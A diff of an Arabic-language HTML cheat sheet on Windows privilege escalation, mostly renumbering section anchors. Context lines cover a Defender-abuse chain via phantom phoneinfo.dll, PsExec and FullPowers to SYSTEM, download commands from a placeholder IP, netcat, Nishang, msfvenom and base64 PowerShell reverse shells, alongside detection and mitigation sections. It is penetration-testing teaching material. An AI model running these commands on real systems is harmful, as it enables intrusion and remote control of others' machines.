-<h4 id="Windows-Local-PrivEsc-s135">2) Object Manager Symbolic Links <a class="anchor" href="#Windows-Local-PrivEsc-s135" aria-label="لينك القسم ده">#</a></h4>
+<h4 id="Windows-Local-PrivEsc-s136">2) Object Manager Symbolic Links <a class="anchor" href="#Windows-Local-PrivEsc-s136" aria-label="لينك القسم ده">#</a></h4>
 <p class="k k-note">ويندوز عنده <strong>Object Manager</strong> (namespace داخلي زي <code>\??\</code> و <code>\Device\</code> و <code>\RPC Control\</code>)‏.‏ أي يوزر يقدر يعمل <strong>symbolic links</strong> في أماكن معيّنة من الـ namespace ده‏.‏ لما تدمجها مع <strong>junction</strong> على فولدر‏،‏ بتخلي مسار شكله عادي (<code>C:\Users\me\folder\file</code>) يتحوّل فعليًا لمسار تاني (<code>C:\Windows\System32\...</code>)‏.‏ فالـ process المميز (Defender) <strong>فاكر إنه بيتعامل مع ملفك</strong> وهو فعليًا بيتعامل مع ملف في System32‏.‏ (ده نفس الأساس اللي في قسم Arbitrary File Delete / Move فوق.)</p>
 <p>🔧 أدوات James Forshaw (<code>CreateSymlink</code> و <code>CreateMountPoint</code> في <strong>symboliclink-testing-tools</strong>) هي المرجع لفهم الفكرة دي‏.‏</p>
-<h4 id="Windows-Local-PrivEsc-s136">3) Cloud Filter API (cfapi) – Cloud Hydration <a class="anchor" href="#Windows-Local-PrivEsc-s136" aria-label="لينك القسم ده">#</a></h4>
+<h4 id="Windows-Local-PrivEsc-s137">3) Cloud Filter API (cfapi) – Cloud Hydration <a class="anchor" href="#Windows-Local-PrivEsc-s137" aria-label="لينك القسم ده">#</a></h4>
 <p class="k k-note"><strong>Cloud Filter API</strong> هو اللي بيخلي OneDrive &quot;Files On-Demand&quot; يشتغل‏:‏ الملف بيظهر على الديسك كـ <strong>placeholder</strong> (فاضي)‏،‏ ولما حد يفتحه‏،‏ الـ <strong>sync provider</strong> بيستقبل <strong>callback</strong> ويجيب المحتوى (&quot;hydration&quot;)‏.‏ أي يوزر يقدر يسجّل نفسه <strong>sync root provider</strong> على فولدر بتاعه‏.‏</p>
 <p class="k k-target">ShieldBreak بيسجّل callback خاص بيه‏،‏ فلما Defender يعمل scan للملف ويطلب المحتوى‏،‏ <strong>اليوزر هو اللي بيقرر المحتوى ده إيه وإمتى يتغيّر</strong> — يعني بيدّي Defender محتوى في الأول ويبدّله بعدين‏.‏</p>
-<h4 id="Windows-Local-PrivEsc-s137">4) CLFS (Common Log File System) <a class="anchor" href="#Windows-Local-PrivEsc-s137" aria-label="لينك القسم ده">#</a></h4>
+<h4 id="Windows-Local-PrivEsc-s138">4) CLFS (Common Log File System) <a class="anchor" href="#Windows-Local-PrivEsc-s138" aria-label="لينك القسم ده">#</a></h4>
 <p class="k k-note"><strong>CLFS</strong> نظام logging جوه kernel ويندوز (ملفات <code>.blf</code>)‏،‏ واتعرف تاريخيًا بثغرات privesc كتير‏.‏ هنا بيُستخدم كجزء من حركة <strong>تبديل الملفات</strong> أثناء الـ scan عشان الملف اللي Defender في الآخر يكتبه يبقى الـ DLL الخبيثة‏.‏</p>
-<h4 id="Windows-Local-PrivEsc-s138">5) Phantom DLL Hijacking عن طريق Scheduled Task <a class="anchor" href="#Windows-Local-PrivEsc-s138" aria-label="لينك القسم ده">#</a></h4>
+<h4 id="Windows-Local-PrivEsc-s139">5) Phantom DLL Hijacking عن طريق Scheduled Task <a class="anchor" href="#Windows-Local-PrivEsc-s139" aria-label="لينك القسم ده">#</a></h4>
 <p class="k k-note"><code>wer.dll</code> (مكتبة Windows Error Reporting) فيها كود <strong>بيحاول يحمّل <code>phoneinfo.dll</code></strong> من System32 — والملف ده <strong>مش موجود افتراضيًا</strong> في ويندوز (<strong>Phantom DLL</strong>)‏.‏ الـ scheduled task <strong>QueueReporting</strong> بيشغّل <code>wermgr.exe -upload</code> بـ &quot;Run with highest privileges&quot;‏.‏ فأول ما <code>phoneinfo.dll</code> يبقى موجود‏،‏ أي تشغيل للـ task ده بيحمّله <strong>كـ SYSTEM</strong>‏.‏</p>
 <p class="k k-target">ده مثال ممتاز لقسم <strong>DLL Hijacking (Phantom DLL)</strong>‏:‏ الصعب مش التحميل‏،‏ الصعب إنك <strong>تكتب في System32</strong> — وده بالظبط اللي ShieldBreak بيحلّه باستغلال Defender‏.‏ (نفس الـ phantom DLL ده ممكن يُستخدم بعد أي primitive يديك كتابة في System32‏،‏ زي SeManageVolume أو SeRestore.)</p>
-<h3 id="Windows-Local-PrivEsc-s139">العيلة‏:‏ ثغرات Defender و Windows التانية من نفس الباحث (2026) <a class="anchor" href="#Windows-Local-PrivEsc-s139" aria-label="لينك القسم ده">#</a></h3>
+<h3 id="Windows-Local-PrivEsc-s140">العيلة‏:‏ ثغرات Defender و Windows التانية من نفس الباحث (2026) <a class="anchor" href="#Windows-Local-PrivEsc-s140" aria-label="لينك القسم ده">#</a></h3>
 <div class="table" tabindex="0"><table><thead><tr>
 <th>الاسم</th>
 <th>CVE</th>
@@ -1470,7 +1525,7 @@ Get-ChildItem \\.\pipe\
 </tr>
 </tbody></table></div>
 <p class="k k-note"><strong>الدرس‏:‏</strong> أي component شغال كـ SYSTEM وبيعمل عمليات على ملفات اليوزر يقدر يتحكم فيها (antivirus‏،‏ backup agents‏،‏ updaters) هو <strong>سطح هجوم</strong>‏.‏ الـ patch بيقفل الطريقة دي بس‏،‏ مش الفكرة كلها‏.‏</p>
-<h3 id="Windows-Local-PrivEsc-s140">Enumeration والكشف (من ناحية الدفاع والـ lab) <a class="anchor" href="#Windows-Local-PrivEsc-s140" aria-label="لينك القسم ده">#</a></h3>
+<h3 id="Windows-Local-PrivEsc-s141">Enumeration والكشف (من ناحية الدفاع والـ lab) <a class="anchor" href="#Windows-Local-PrivEsc-s141" aria-label="لينك القسم ده">#</a></h3>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="rtl">نسخة Defender (engine / platform)</bdi></span>
 Get-MpComputerStatus | select AMEngineVersion,AMProductVersion,AntivirusEnabled,RealTimeProtectionEnabled,IsTamperProtected
 
@@ -1492,7 +1547,7 @@ Get-ChildItem &quot;HKLM:\SOFTWARE\Microsoft\Windows\CurrentVersion\Explorer\Syn
 <li><strong>QueueReporting</strong> اتشغّل في وقت غريب أو <code>wermgr.exe</code> عمل process ابن (<code>conhost.exe</code> / <code>cmd.exe</code>) كـ SYSTEM = مريب‏.‏</li>
 <li><strong>Sync root provider</strong> متسجّل باسم مش معروف (مش OneDrive / Dropbox / Google Drive) = مريب‏.‏</li>
 </ul>
-<h3 id="Windows-Local-PrivEsc-s141">الحماية (لحد ما الـ patch يتطبق) <a class="anchor" href="#Windows-Local-PrivEsc-s141" aria-label="لينك القسم ده">#</a></h3>
+<h3 id="Windows-Local-PrivEsc-s142">الحماية (لحد ما الـ patch يتطبق) <a class="anchor" href="#Windows-Local-PrivEsc-s142" aria-label="لينك القسم ده">#</a></h3>
 <ul>
 <li>طبّق آخر <strong>Defender platform / engine updates</strong> (Defender بيتحدّث لوحده غالبًا‏،‏ اتأكد إن الجهاز بياخدها)‏.‏</li>
 <li>خلي <strong>Tamper Protection</strong> شغال‏.‏</li>
@@ -1501,7 +1556,7 @@ Get-ChildItem &quot;HKLM:\SOFTWARE\Microsoft\Windows\CurrentVersion\Explorer\Syn
 <li>EDR rules على‏:‏ <code>wermgr.exe</code> أو <code>conhost.exe</code> بيعملوا processes غير متوقعة‏،‏ تحميل DLL جديدة من System32 خارج وقت الـ updates‏،‏ تعديل <code>phoneinfo.dll</code>‏،‏ تشغيل غير طبيعي لـ QueueReporting‏.‏</li>
 <li>قلّل عدد الحسابات اللي ليها local admin‏،‏ واعمل hunting في الـ telemetry من يوم 12 أغسطس 2026‏.‏</li>
 </ul>
-<h2 id="Windows-Local-PrivEsc-s142">From Admin / High to SYSTEM <a class="anchor" href="#Windows-Local-PrivEsc-s142" aria-label="لينك القسم ده">#</a></h2>
+<h2 id="Windows-Local-PrivEsc-s143">From Admin / High to SYSTEM <a class="anchor" href="#Windows-Local-PrivEsc-s143" aria-label="لينك القسم ده">#</a></h2>
 <p class="tools"><a class="tool" dir="ltr" href="https://learn.microsoft.com/en-us/sysinternals/downloads/psexec">Microsoft Sysinternals PsExec</a>
 <a class="tool" dir="ltr" href="https://github.com/decoder-it/psgetsystem"><svg aria-hidden="true"><use href="#i-git"/></svg>decoder-it/psgetsystem</a></p>
 <figure><img src="images/diag-lpe-admin-system.png" alt="من Admin لـ SYSTEM" width="1500" height="358" loading="lazy" decoding="async"><figcaption>من local admin (high integrity) لـ SYSTEM‏:‏ <strong>PsExec -s</strong> (service ‏←‏ 7045)‏،‏ <strong>scheduled task / service</strong> كـ SYSTEM (4698 / 7045)‏،‏ <strong>token theft</strong> بـ SeDebug‏،‏ أو <strong>PPID spoofing</strong>‏.‏ كلها شغالة‏،‏ والفرق في الأثر اللي بتسيبه‏.‏</figcaption></figure>
@@ -1527,15 +1582,15 @@ schtasks /delete /tn evil /f
 <li><strong>Service / Task جديدة‏:‏</strong> نفس الفكرة يدوي — الـ services والـ tasks بـ <code>/ru SYSTEM</code> بتشتغل كـ SYSTEM‏.‏</li>
 <li><strong>psgetsystem‏:‏</strong> بيستخدم SeDebugPrivilege (اللي الأدمن عنده) عشان يعمل process جديد <strong>ابنه الـ parent بتاعه process شغال كـ SYSTEM</strong> (زي <code>winlogon</code>)‏،‏ فيورث الـ token بتاعه‏.‏</li>
 </ul>
-<h3 id="Windows-Local-PrivEsc-s143">From LOCAL SERVICE / NETWORK SERVICE to Full Privileges <a class="anchor" href="#Windows-Local-PrivEsc-s143" aria-label="لينك القسم ده">#</a></h3>
+<h3 id="Windows-Local-PrivEsc-s144">From LOCAL SERVICE / NETWORK SERVICE to Full Privileges <a class="anchor" href="#Windows-Local-PrivEsc-s144" aria-label="لينك القسم ده">#</a></h3>
 <p class="tools"><a class="tool" dir="ltr" href="https://github.com/itm4n/FullPowers"><svg aria-hidden="true"><use href="#i-git"/></svg>itm4n/FullPowers</a></p>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>whoami /priv             <span class="c"> # <bdi dir="rtl">privileges قليلة (من غير SeImpersonate مثلًا)</bdi></span>
 .\FullPowers.exe -c &quot;C:\Users\Public\nc64.exe &lt;IP&gt; &lt;PORT&gt; -e cmd&quot; -z</code></pre></div>
-<p class="k k-note"><strong>الشرح‏:‏</strong> لو بقيت <code>LOCAL SERVICE</code> أو <code>NETWORK SERVICE</code> بس الـ service اتعملت بـ privileges محدودة (من غير SeImpersonate)‏،‏ <strong>FullPowers</strong> بيعمل scheduled task بنفس الحساب — والـ task بياخد <strong>كل الـ privileges الافتراضية</strong> للحساب ده (بما فيها <strong>SeImpersonate</strong> و <strong>SeAssignPrimaryToken</strong>)‏.‏ بعدها تستخدم Potato ‏←‏ SYSTEM‏.‏</p>
+<p class="k k-note"><strong>الشرح‏:‏</strong> لو بقيت <code>LOCAL SERVICE</code> أو <code>NETWORK SERVICE</code> بس الـ service اتعملت بـ privileges محدودة (من غير SeImpersonate)‏،‏ <strong>FullPowers</strong> بيعمل scheduled task بنفس الحساب وبيطلب فيه <strong>الـ privileges الافتراضية</strong> للحساب ده بالاسم (ومنها <strong>SeImpersonate</strong> و <strong>SeAssignPrimaryToken</strong>)‏.‏ بعدها تستخدم Potato ‏←‏ SYSTEM‏.‏ الخطوات كاملة في سيناريو الـ Restricted Token في القسم 6‏.‏</p>
 <blockquote>
 <p class="k k-lab"><strong>مثال تطبيقي‏:‏</strong> بعد UAC bypass عندنا cmd <strong>High</strong> كـ local admin‏،‏ بس <code>lsadump::secrets</code> محتاج SYSTEM ‏←‏ <code>PsExec64.exe -accepteula -s -i cmd.exe</code> ‏←‏ <code>whoami</code> = <code>nt authority\system</code> ‏←‏ <code>lsadump::secrets</code> و <code>lsadump::sam</code>‏.‏ أهدى بديل‏:‏ scheduled task واحد مؤقت كـ SYSTEM وامسحه بعدها‏.‏</p>
 </blockquote>
-<h2 id="Windows-Local-PrivEsc-s144"><span class="num">17‏.‏</span> File Transfer <a class="anchor" href="#Windows-Local-PrivEsc-s144" aria-label="لينك القسم ده">#</a></h2>
+<h2 id="Windows-Local-PrivEsc-s145"><span class="num">17‏.‏</span> File Transfer <a class="anchor" href="#Windows-Local-PrivEsc-s145" aria-label="لينك القسم ده">#</a></h2>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>certutil -urlcache -split -f http://&lt;IP&gt;/file.exe C:\Users\Public\file.exe
 iwr -Uri http://&lt;IP&gt;/file.exe -OutFile C:\Users\Public\file.exe
 (New-Object Net.WebClient).DownloadFile('http://&lt;IP&gt;/file.exe','C:\Users\Public\file.exe')
@@ -1550,22 +1605,22 @@ impacket-smbserver share . -smb2support</code></pre></div>
 <li><strong>SMB</strong>‏:‏ بتعمل share على جهازك بـ impacket وتنسخ منه مباشرة (أو تشغّل من غير ما تنسخ‏:‏ <code>\\&lt;IP&gt;\share\file.exe</code>)‏.‏</li>
 <li><code>C:\Users\Public</code> فولدر أي يوزر يقدر يكتب فيه‏.‏</li>
 </ul>
-<h2 id="Windows-Local-PrivEsc-s145"><span class="num">18‏.‏</span> Reverse Shells <a class="anchor" href="#Windows-Local-PrivEsc-s145" aria-label="لينك القسم ده">#</a></h2>
-<h3 id="Windows-Local-PrivEsc-s146">Netcat <a class="anchor" href="#Windows-Local-PrivEsc-s146" aria-label="لينك القسم ده">#</a></h3>
+<h2 id="Windows-Local-PrivEsc-s146"><span class="num">18‏.‏</span> Reverse Shells <a class="anchor" href="#Windows-Local-PrivEsc-s146" aria-label="لينك القسم ده">#</a></h2>
+<h3 id="Windows-Local-PrivEsc-s147">Netcat <a class="anchor" href="#Windows-Local-PrivEsc-s147" aria-label="لينك القسم ده">#</a></h3>
 <p class="tools"><a class="tool" dir="ltr" href="https://github.com/int0x33/nc.exe"><svg aria-hidden="true"><use href="#i-git"/></svg>int0x33/nc.exe</a></p>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>nc -lvnp &lt;PORT&gt;                                   <span class="c"> # <bdi dir="rtl">على جهازك</bdi></span></code></pre></div>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>iwr -Uri http://&lt;IP&gt;/nc64.exe -OutFile C:\Users\Public\nc64.exe
 C:\Users\Public\nc64.exe &lt;IP&gt; &lt;PORT&gt; -e cmd       <span class="c"> # <bdi dir="rtl">على الضحية</bdi></span></code></pre></div>
 <p class="k k-note"><strong>الشرح‏:‏</strong> <code>-e cmd</code> بيوصّل الـ input / output بتاع <code>cmd.exe</code> بالاتصال‏،‏ فتتحكم في الجهاز من الـ listener‏.‏</p>
-<h3 id="Windows-Local-PrivEsc-s147">Invoke-PowerShellTcp (Nishang) <a class="anchor" href="#Windows-Local-PrivEsc-s147" aria-label="لينك القسم ده">#</a></h3>
+<h3 id="Windows-Local-PrivEsc-s148">Invoke-PowerShellTcp (Nishang) <a class="anchor" href="#Windows-Local-PrivEsc-s148" aria-label="لينك القسم ده">#</a></h3>
 <p class="tools"><a class="tool" dir="ltr" href="https://github.com/samratashok/nishang"><svg aria-hidden="true"><use href="#i-git"/></svg>samratashok/nishang</a></p>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>. .\Invoke-PowerShellTcp.ps1
 Invoke-PowerShellTcp -Reverse -IPAddress &lt;IP&gt; -Port &lt;PORT&gt;</code></pre></div>
 <p class="k k-note"><strong>الشرح‏:‏</strong> reverse shell بـ PowerShell خالص من غير ملفات exe‏.‏</p>
-<h3 id="Windows-Local-PrivEsc-s148">msfvenom <a class="anchor" href="#Windows-Local-PrivEsc-s148" aria-label="لينك القسم ده">#</a></h3>
+<h3 id="Windows-Local-PrivEsc-s149">msfvenom <a class="anchor" href="#Windows-Local-PrivEsc-s149" aria-label="لينك القسم ده">#</a></h3>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>msfvenom -p windows/x64/shell_reverse_tcp LHOST=&lt;IP&gt; LPORT=&lt;PORT&gt; -f exe -o shell.exe</code></pre></div>
 <p class="k k-note"><strong>الشرح‏:‏</strong> بيعمل exe فيه reverse shell‏.‏ <code>windows/x64/shell_reverse_tcp</code> = <strong>stageless</strong> (بيشتغل مع <code>nc</code>)‏.‏ لو استخدمت <code>shell/reverse_tcp</code> (staged) لازم <code>multi/handler</code> في Metasploit‏.‏</p>
-<h3 id="Windows-Local-PrivEsc-s149">PowerShell Base64 One-liner (Python generator) <a class="anchor" href="#Windows-Local-PrivEsc-s149" aria-label="لينك القسم ده">#</a></h3>
+<h3 id="Windows-Local-PrivEsc-s150">PowerShell Base64 One-liner (Python generator) <a class="anchor" href="#Windows-Local-PrivEsc-s150" aria-label="لينك القسم ده">#</a></h3>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>#!/usr/bin/env python3
 import sys
 import base64
@@ -1586,7 +1641,7 @@ if __name__ == &quot;__main__&quot;:
     main()</code></pre></div>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>python3 base64_powershell.py &lt;IP&gt; &lt;PORT&gt;</code></pre></div>
 <p class="k k-note"><strong>الشرح‏:‏</strong> السكريبت بيولّد reverse shell بـ PowerShell (TCPClient بيقرا الأوامر من الاتصال‏،‏ ينفذها بـ <code>iex</code>‏،‏ ويرجّع النتيجة)‏،‏ وبيعمله <strong>Base64 بـ UTF-16LE</strong> لأن <code>powershell -e</code> (EncodedCommand) بيطلب الـ encoding ده بالظبط‏.‏ <code>-nop</code> من غير profile‏،‏ <code>-w hidden</code> من غير نافذة‏.‏ (اتبسّط <code>encode(&#39;utf16&#39;)[2:]</code> لـ <code>encode(&#39;utf-16-le&#39;)</code> — نفس النتيجة من غير شيل الـ BOM يدوي.)</p>
-<h2 id="Windows-Local-PrivEsc-s150"><span class="num">19‏.‏</span> Cross Compilation <a class="anchor" href="#Windows-Local-PrivEsc-s150" aria-label="لينك القسم ده">#</a></h2>
+<h2 id="Windows-Local-PrivEsc-s151"><span class="num">19‏.‏</span> Cross Compilation <a class="anchor" href="#Windows-Local-PrivEsc-s151" aria-label="لينك القسم ده">#</a></h2>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>sudo apt install mingw-w64             <span class="c"> # <bdi dir="ltr">Debian / Kali / Ubuntu</bdi></span>
 sudo pacman -S mingw-w64-gcc           <span class="c"> # <bdi dir="ltr">Arch</bdi></span>
 
@@ -1595,20 +1650,20 @@ i686-w64-mingw32-gcc hello.c -static -o hello32.exe                             
 x86_64-w64-mingw32-gcc -shared -o evil.dll evil.c                                    <span class="c"> # <bdi dir="ltr">DLL</bdi></span>
 x86_64-w64-mingw32-gcc -mwindows -municode -O2 -s -o simpleService.exe simpleService.c  <span class="c"> # <bdi dir="ltr">Windows service</bdi></span></code></pre></div>
 <p class="k k-note"><strong>الشرح‏:‏</strong> بتعمل compile لـ exe / DLL ويندوز من جهاز Linux‏.‏ <code>-static</code> بيدمج المكتبات جوه الملف عشان ميحتاجش DLLs على الضحية‏.‏ <code>-mwindows</code> من غير console window‏،‏ <code>-municode</code> بيستخدم <code>wmain</code> (Unicode)‏،‏ <code>-s</code> بيشيل الـ symbols‏.‏</p>
-<h2 id="Windows-Local-PrivEsc-s151"><span class="num">20‏.‏</span> Enumeration Scripts <a class="anchor" href="#Windows-Local-PrivEsc-s151" aria-label="لينك القسم ده">#</a></h2>
-<h3 id="Windows-Local-PrivEsc-s152">winPEAS <a class="anchor" href="#Windows-Local-PrivEsc-s152" aria-label="لينك القسم ده">#</a></h3>
+<h2 id="Windows-Local-PrivEsc-s152"><span class="num">20‏.‏</span> Enumeration Scripts <a class="anchor" href="#Windows-Local-PrivEsc-s152" aria-label="لينك القسم ده">#</a></h2>
+<h3 id="Windows-Local-PrivEsc-s153">winPEAS <a class="anchor" href="#Windows-Local-PrivEsc-s153" aria-label="لينك القسم ده">#</a></h3>
 <p class="tools"><a class="tool" dir="ltr" href="https://github.com/peass-ng/PEASS-ng/tree/master/winPEAS"><svg aria-hidden="true"><use href="#i-git"/></svg>peass-ng/PEASS-ng</a></p>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>.\winPEASx64.exe                     <span class="c"> # <bdi dir="rtl">كل الفحوصات</bdi></span>
 .\winPEASx64.exe quiet servicesinfo  <span class="c"> # <bdi dir="rtl">الـ services بس</bdi></span>
 .\winPEASx64.exe log                 <span class="c"> # <bdi dir="rtl">يحفظ في out.txt</bdi></span>
 . .\winPEAS.ps1                      <span class="c"> # <bdi dir="rtl">نسخة PowerShell (winPEAS/winPEASps1/winPEAS.ps1)</bdi></span></code></pre></div>
 <p class="k k-note"><strong>الشرح‏:‏</strong> أشمل أداة‏:‏ بتفحص كل التكنيكات اللي في النوتة دي وبتلوّن النتايج (<span class="sig high" role="img" aria-label="صاخب"></span> أحمر/أصفر = احتمال كبير)‏.‏ نسخة <code>.ps1</code> مفيدة لو الـ exe اتمسك‏.‏</p>
-<h3 id="Windows-Local-PrivEsc-s153">PrivescCheck <a class="anchor" href="#Windows-Local-PrivEsc-s153" aria-label="لينك القسم ده">#</a></h3>
+<h3 id="Windows-Local-PrivEsc-s154">PrivescCheck <a class="anchor" href="#Windows-Local-PrivEsc-s154" aria-label="لينك القسم ده">#</a></h3>
 <p class="tools"><a class="tool" dir="ltr" href="https://github.com/itm4n/PrivescCheck"><svg aria-hidden="true"><use href="#i-git"/></svg>itm4n/PrivescCheck</a></p>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>powershell -ep bypass -c &quot;. .\PrivescCheck.ps1; Invoke-PrivescCheck&quot;
 powershell -ep bypass -c &quot;. .\PrivescCheck.ps1; Invoke-PrivescCheck -Extended -Report PrivescCheck_$($env:COMPUTERNAME) -Format TXT,HTML&quot;</code></pre></div>
 <p class="k k-note"><strong>الشرح‏:‏</strong> سكريبت PowerShell نضيف ودقيق (نتايج false positive أقل من winPEAS)‏.‏ <code>-Extended</code> فحوصات إضافية‏،‏ <code>-Report</code> يحفظ تقرير‏.‏ <code>-ep bypass</code> بيتخطى الـ Execution Policy (مش حماية أمنية‏،‏ مجرد إعداد)‏.‏</p>
-<h3 id="Windows-Local-PrivEsc-s154">PowerUp <a class="anchor" href="#Windows-Local-PrivEsc-s154" aria-label="لينك القسم ده">#</a></h3>
+<h3 id="Windows-Local-PrivEsc-s155">PowerUp <a class="anchor" href="#Windows-Local-PrivEsc-s155" aria-label="لينك القسم ده">#</a></h3>
 <p class="tools"><a class="tool" dir="ltr" href="https://github.com/PowerShellMafia/PowerSploit/tree/master/Privesc"><svg aria-hidden="true"><use href="#i-git"/></svg>PowerShellMafia/PowerSploit</a></p>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>. .\PowerUp.ps1
 Invoke-AllChecks                    <span class="c"> # <bdi dir="rtl">أو Invoke-PrivescAudit -HTMLReport</bdi></span>
@@ -1617,26 +1672,26 @@ Get-UnquotedService                 <span class="c"> # <bdi dir="ltr">unquoted p
 Get-ModifiableServiceFile           <span class="c"> # <bdi dir="rtl">binaries قابلة للكتابة</bdi></span>
 Invoke-ServiceAbuse -Name &lt;SERVICE&gt; -UserName &lt;USER&gt;  <span class="c"> # <bdi dir="rtl">استغلال: يضيف اليوزر لـ Administrators</bdi></span></code></pre></div>
 <p class="k k-note"><strong>الشرح‏:‏</strong> فحص + <strong>استغلال</strong> في نفس الأداة‏.‏ قديمة ومعروفة لـ Defender‏.‏</p>
-<h3 id="Windows-Local-PrivEsc-s155">SharpUp / Seatbelt <a class="anchor" href="#Windows-Local-PrivEsc-s155" aria-label="لينك القسم ده">#</a></h3>
+<h3 id="Windows-Local-PrivEsc-s156">SharpUp / Seatbelt <a class="anchor" href="#Windows-Local-PrivEsc-s156" aria-label="لينك القسم ده">#</a></h3>
 <p class="tools"><a class="tool" dir="ltr" href="https://github.com/GhostPack/SharpUp"><svg aria-hidden="true"><use href="#i-git"/></svg>GhostPack/SharpUp</a>
 <a class="tool" dir="ltr" href="https://github.com/GhostPack/Seatbelt"><svg aria-hidden="true"><use href="#i-git"/></svg>GhostPack/Seatbelt</a></p>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>.\SharpUp.exe audit
 .\Seatbelt.exe -group=all
 .\Seatbelt.exe -group=user</code></pre></div>
 <p class="k k-note"><strong>الشرح‏:‏</strong> <strong>SharpUp</strong> = PowerUp مكتوب بـ C#‏.‏ <strong>Seatbelt</strong> أداة situational awareness‏:‏ بتجمع معلومات كتير عن الجهاز (credentials‏،‏ إعدادات أمنية‏،‏ history‏،‏ tokens) من غير استغلال‏.‏</p>
-<h3 id="Windows-Local-PrivEsc-s156">BeRoot <a class="anchor" href="#Windows-Local-PrivEsc-s156" aria-label="لينك القسم ده">#</a></h3>
+<h3 id="Windows-Local-PrivEsc-s157">BeRoot <a class="anchor" href="#Windows-Local-PrivEsc-s157" aria-label="لينك القسم ده">#</a></h3>
 <p class="tools"><a class="tool" dir="ltr" href="https://github.com/AlessandroZ/BeRoot"><svg aria-hidden="true"><use href="#i-git"/></svg>AlessandroZ/BeRoot</a></p>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>.\beRoot.exe</code></pre></div>
 <p class="k k-note"><strong>الشرح‏:‏</strong> بتفحص الـ misconfigurations الشائعة (services‏،‏ AlwaysInstallElevated‏،‏ tasks‏،‏ فولدرات قابلة للكتابة في الـ PATH)‏.‏</p>
-<h3 id="Windows-Local-PrivEsc-s157">Privesc (enjoiz) <a class="anchor" href="#Windows-Local-PrivEsc-s157" aria-label="لينك القسم ده">#</a></h3>
+<h3 id="Windows-Local-PrivEsc-s158">Privesc (enjoiz) <a class="anchor" href="#Windows-Local-PrivEsc-s158" aria-label="لينك القسم ده">#</a></h3>
 <p class="tools"><a class="tool" dir="ltr" href="https://github.com/enjoiz/Privesc"><svg aria-hidden="true"><use href="#i-git"/></svg>enjoiz/Privesc</a></p>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>. .\privesc.ps1</code></pre></div>
 <p class="k k-note"><strong>الشرح‏:‏</strong> سكريبت PowerShell بسيط بيدوّر على الـ misconfigurations اللي بتوصل لـ privesc‏.‏</p>
-<h3 id="Windows-Local-PrivEsc-s158">PrivKit (Cobalt Strike BOF) <a class="anchor" href="#Windows-Local-PrivEsc-s158" aria-label="لينك القسم ده">#</a></h3>
+<h3 id="Windows-Local-PrivEsc-s159">PrivKit (Cobalt Strike BOF) <a class="anchor" href="#Windows-Local-PrivEsc-s159" aria-label="لينك القسم ده">#</a></h3>
 <p class="tools"><a class="tool" dir="ltr" href="https://github.com/merterpreter/PrivKit"><svg aria-hidden="true"><use href="#i-git"/></svg>merterpreter/PrivKit</a></p>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>beacon&gt; privcheck</code></pre></div>
 <p class="k k-note"><strong>الشرح‏:‏</strong> <strong>Beacon Object File</strong> بيشتغل جوه الـ beacon نفسه (من غير process جديد ولا PowerShell) وبيفحص‏:‏ unquoted paths‏،‏ AlwaysInstallElevated‏،‏ autologon‏،‏ credential manager‏،‏ الـ privileges‏،‏ services و tasks قابلة للتعديل‏.‏</p>
-<h2 id="Windows-Local-PrivEsc-s159">Mitigation (الحماية من كل تكنيك) <a class="anchor" href="#Windows-Local-PrivEsc-s159" aria-label="لينك القسم ده">#</a></h2>
+<h2 id="Windows-Local-PrivEsc-s160">Mitigation (الحماية من كل تكنيك) <a class="anchor" href="#Windows-Local-PrivEsc-s160" aria-label="لينك القسم ده">#</a></h2>
 <div class="table" tabindex="0"><table><thead><tr>
 <th>التكنيك</th>
 <th>الحماية</th>
@@ -1718,14 +1773,14 @@ Invoke-ServiceAbuse -Name &lt;SERVICE&gt; -UserName &lt;USER&gt;  <span class="c
 <td>آخر Defender engine updates‏،‏ Tamper Protection‏،‏ ASR في Block‏،‏ WDAC‏،‏ مراقبة <code>phoneinfo.dll</code> و QueueReporting</td>
 </tr>
 </tbody></table></div>
-<h2 id="Windows-Local-PrivEsc-s160"><span class="num">21‏.‏</span> AMSI (للمعرفة) <a class="anchor" href="#Windows-Local-PrivEsc-s160" aria-label="لينك القسم ده">#</a></h2>
+<h2 id="Windows-Local-PrivEsc-s161"><span class="num">21‏.‏</span> AMSI (للمعرفة) <a class="anchor" href="#Windows-Local-PrivEsc-s161" aria-label="لينك القسم ده">#</a></h2>
 <p class="k k-note"><strong>الفكرة‏:‏</strong> <strong>AMSI</strong> (Antimalware Scan Interface) واجهة بتخلي PowerShell و .NET و VBScript و JScript يبعتوا أي كود <strong>قبل تنفيذه</strong> للـ antivirus يفحصه — حتى لو الكود متحمّل في الذاكرة أو متعمل له obfuscation‏.‏ ده السبب إن PowerUp و PowerView بيتمسكوا حتى لو حمّلتهم بـ <code>iex</code>‏.‏</p>
 <p class="k k-note"><strong>إزاي بيشتغل‏:‏</strong> PowerShell بينادي <code>AmsiScanBuffer()</code> من <code>amsi.dll</code> قبل ما ينفّذ أي script block‏،‏ والـ AV بيرد بـ clean أو malicious‏.‏</p>
